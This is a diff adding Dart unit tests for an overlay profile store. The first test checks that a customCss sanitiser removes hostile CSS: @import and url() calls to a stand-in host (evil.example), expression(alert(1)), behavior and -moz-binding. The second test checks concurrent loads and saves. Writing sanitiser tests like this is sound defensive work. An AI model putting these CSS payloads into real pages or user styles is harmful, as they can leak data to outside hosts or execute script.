@@ -385,6 +385,62 @@ void main() {
         }
       }
     });
+
+    test('fromJson and copyWith sanitize dangerous directives from customCss', () {
+      const dangerousCss = '''
+@import url("https://evil.example/leak.css");
+@IMPORT "https://evil.example/other.css";
+.ov-card {
+  border-width: 2px;
+  background-image: url(https://evil.example/pixel.png);
+  background: image-set(url("a.png") 1x, url("b.png") 2x);
+  width: expression(alert(1));
+  behavior: url(#default#VML);
+  -moz-binding: url("https://evil.example/xbl.xml#x");
+}
+''';
+      final fromJson = OverlayProfile.fromJson({
+        ...OverlayPresets.defaults().first.toJson(),
+        'customCss': dangerousCss,
+      });
+      for (final css in [
+        fromJson.customCss,
+        OverlayPresets.defaults().first.copyWith(customCss: dangerousCss).customCss,
+      ]) {
+        expect(css.toLowerCase(), isNot(contains('@import')));
+        expect(css.toLowerCase(), isNot(contains('url(')));
+        expect(css.toLowerCase(), isNot(contains('image-set(')));
+        expect(css.toLowerCase(), isNot(contains('expression(')));
+        expect(css.toLowerCase(), isNot(contains('behavior:')));
+        expect(css.toLowerCase(), isNot(contains('-moz-binding:')));
+        expect(css, contains('.ov-card {'));
+        expect(css, contains('border-width: 2px;'));
+      }
+    });
+
+    test('concurrent loadProfiles and saveProfile on empty dir complete cleanly and preserve save', () async {
+      final freshDir = await Directory.systemTemp.createTemp('pkscope_overlay_race_');
+      try {
+        final freshStore = OverlayProfileStore(databaseDirectory: freshDir.path);
+        final custom = OverlayPresets.defaults().first.copyWith(
+          id: 'race-test',
+          name: 'Race Safe Profile',
+        );
+        final results = await Future.wait([
+          freshStore.loadProfiles(),
+          freshStore.loadProfiles(),
+          freshStore.saveProfile(custom),
+        ]);
+        expect(results[0], isA<List<OverlayProfile>>());
+        expect(results[1], isA<List<OverlayProfile>>());
+        final loaded = await freshStore.loadProfiles();
+        expect(loaded.any((p) => p.id == 'race-test'), isTrue);
+      } finally {
+        if (freshDir.existsSync()) {
+          await freshDir.delete(recursive: true);
+        }
+      }
+    });
   });
 
   group('OverlayI18n 13-language parity', () {
